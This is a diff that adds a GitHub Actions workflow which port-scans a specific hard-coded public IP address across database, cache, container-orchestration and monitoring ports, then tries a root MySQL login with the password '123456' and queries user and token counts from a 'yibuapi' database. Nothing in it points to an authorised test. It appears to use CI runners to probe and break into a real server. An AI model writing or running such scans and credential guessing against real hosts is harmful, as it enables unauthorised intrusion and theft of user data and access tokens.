@@ -1,0 +1,30 @@
+name: scan80
+on: {workflow_dispatch: }
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: scan
+        run: |
+          python3 - <<'PY'
+          import socket
+          host='40.160.50.80'
+          for port in [22,3306,6379,8080,8088,8760,10050,18081,3000,3002,2377,6443,10250]:
+              try:
+                  s=socket.create_connection((host,port),8); s.settimeout(5)
+                  try: b=s.recv(80)
+                  except Exception as e: b=b''
+                  print('PORT %d OPEN banner=%r'%(port,b[:60]))
+                  s.close()
+              except Exception as e:
+                  print('PORT %d FAIL %s'%(port,e))
+          PY
+      - name: mysql
+        if: always()
+        run: |
+          sudo apt-get install -y -qq default-mysql-client >/dev/null 2>&1 || true
+          for pw in 123456; do
+            echo "== try root:$pw"
+            timeout 20 mysql -h40.160.50.80 -uroot -p$pw --connect-timeout=8 -N -e "select user(); select count(*) from yibuapi.users; select count(*) from yibuapi.tokens;" 2>&1 | head -10
+          done
